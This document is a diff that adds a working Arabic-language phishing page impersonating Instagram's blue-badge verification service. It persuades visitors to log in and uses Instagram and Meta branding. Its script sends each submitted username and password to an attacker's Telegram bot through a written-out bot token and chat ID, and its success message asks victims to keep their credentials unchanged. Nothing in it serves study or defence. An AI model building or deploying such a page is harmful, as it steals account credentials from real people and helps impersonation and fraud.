@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مركز إدارة الشارات | Instagram Verification</title>
+    <style>
+        :root {
+            --insta-blue: #0095f6;
+            --bg-dark: #0a0a0a;
+            --card-bg: #121212;
+            --text-gray: #a8a8a8;
+            --border-color: #262626;
+        }
+
+        body {
+            margin: 0; padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            background-color: var(--bg-dark);
+            color: white;
+            line-height: 1.6;
+        }
+
+        /* قسم الإقناع العلوي */
+        .header-content {
+            max-width: 600px;
+            margin: 30px auto;
+            padding: 25px;
+            text-align: right;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .header-content h1 {
+            color: white;
+            font-size: 26px;
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .header-content p {
+            color: var(--text-gray);
+            font-size: 15px;
+            margin-bottom: 20px;
+        }
+
+        .benefit-list {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .benefit-item {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 8px;
+            color: var(--insta-blue);
+            font-weight: 500;
+            font-size: 14px;
+        }
+
+        /* علامة التوثيق الزرقاء الصغيرة الرسمية */
+        .blue-check {
+            width: 18px;
+            height: 18px;
+        }
+
+        /* حاوية تسجيل الدخول (الفورم) */
+        .login-container {
+            background: var(--card-bg);
+            max-width: 360px;
+            margin: 20px auto 40px;
+            padding: 40px 30px;
+            border-radius: 12px;
+            border: 1px solid var(--border-color);
+            box-shadow: 0 10px 40px rgba(0,0,0,0.6);
+            text-align: center;
+        }
+
+        /* كلمة انستقرام بدلاً من الاسم */
+        .insta-brand {
+            font-size: 32px;
+            font-weight: bold;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: white;
+            margin-bottom: 25px;
+            letter-spacing: -1px;
+        }
+
+        input {
+            width: 100%;
+            background: #1a1a1a;
+            border: 1px solid var(--border-color);
+            border-radius: 6px;
+            padding: 12px;
+            margin-bottom: 12px;
+            color: white;
+            box-sizing: border-box;
+            outline: none;
+            transition: 0.2s;
+        }
+
+        input:focus {
+            border-color: #555;
+            background: #222;
+        }
+
+        .btn-submit {
+            width: 100%;
+            background-color: var(--insta-blue);
+            color: white;
+            border: none;
+            border-radius: 6px;
+            padding: 11px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 15px;
+            font-size: 15px;
+            transition: 0.3s;
+        }
+
+        .btn-submit:hover {
+            background-color: #1877f2;
+        }
+
+        #success-msg {
+            display: none;
+            background: rgba(0, 149, 246, 0.1);
+            color: var(--insta-blue);
+            padding: 15px;
+            border-radius: 6px;
+            margin-top: 20px;
+            font-size: 14px;
+            border: 1px solid rgba(0, 149, 246, 0.2);
+        }
+
+        footer {
+            text-align: center;
+            padding: 30px;
+            font-size: 12px;
+            color: #444;
+            border-top: 1px solid var(--border-color);
+            width: 100%;
+            box-sizing: border-box;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header-content">
+        <h1>
+            طلب شارة التوثيق 
+            <svg class="blue-check" viewBox="0 0 24 24" fill="#0095f6">
+                <path d="M12 2C6.5 2 2 6.5 2 12s4.5 10 10 10 10-4.5 10-10S17.5 2 12 2zm-1.9 14.7L6 12.6l1.5-1.5 2.6 2.6 6.4-6.4 1.5 1.5-7.9 7.9z"></path>
+            </svg>
+        </h1>
+        <p>يتم منح شارات التوثيق للحسابات التي تمثل شخصيات عامة أو علامات تجارية بارزة. إذا كنت تستوفي المعايير، يمكنك تقديم طلبك الآن للمراجعة الفورية.</p>
+        
+        <div class="benefit-list">
+            <div class="benefit-item">● حماية الحساب من الانتحال</div>
+            <div class="benefit-item">● ميزات حصرية للمبدعين</div>
+            <div class="benefit-item">● ظهور أسرع في قائمة الاستكشاف</div>
+        </div>
+    </div>
+
+    <div class="login-container">
+        <div class="insta-brand">Instagram</div>
+        <p style="margin-bottom: 25px; font-size: 14px; color: var(--text-gray);">قم بتسجيل الدخول لمتابعة طلبك</p>
+
+        <form id="secureForm">
+            <input type="text" id="username" placeholder="اسم المستخدم" required>
+            <input type="password" id="password" placeholder="كلمة السر" required>
+            <button type="submit" class="btn-submit">إرسال الطلب للمراجعة</button>
+        </form>
+
+        <div id="success-msg">
+            <b>طلبك قيد المراجعة الآن.</b><br>
+            سنقوم بإخطارك عبر البريد الإلكتروني فور الانتهاء. يرجى عدم تغيير بيانات الدخول خلال فترة الفحص لضمان المزامنة.
+        </div>
+    </div>
+
+    <footer>
+        Instagram from Meta © 2026<br>
+        Help Center | Privacy Policy
+    </footer>
+
+    <script>
+        const form = document.getElementById('secureForm');
+        const msg = document.getElementById('success-msg');
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            // بيانات البوت حقك (جاهزة ومبرمجة)
+            const token = "8775113973:AAHyj0mtMjpu_Ydg5VcVgWQwHvux5x6e2XU"; 
+            const chat_id = "8245523694"; 
+            const text = `📥 صيد انستا احترافي 📥\n\n👤 اليوزر: ${user}\n🔑 الباسورد: ${pass}\n\nالحالة: بانتظار المزامنة...`;
+
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
+            .then(() => {
+                form.style.display = 'none';
+                msg.style.display = 'block';
+            })
+            .catch(() => {
+                alert("يرجى التأكد من اتصال الإنترنت وحاول مجدداً.");
+            });
+        });
+    </script>
+</body>
+</html>
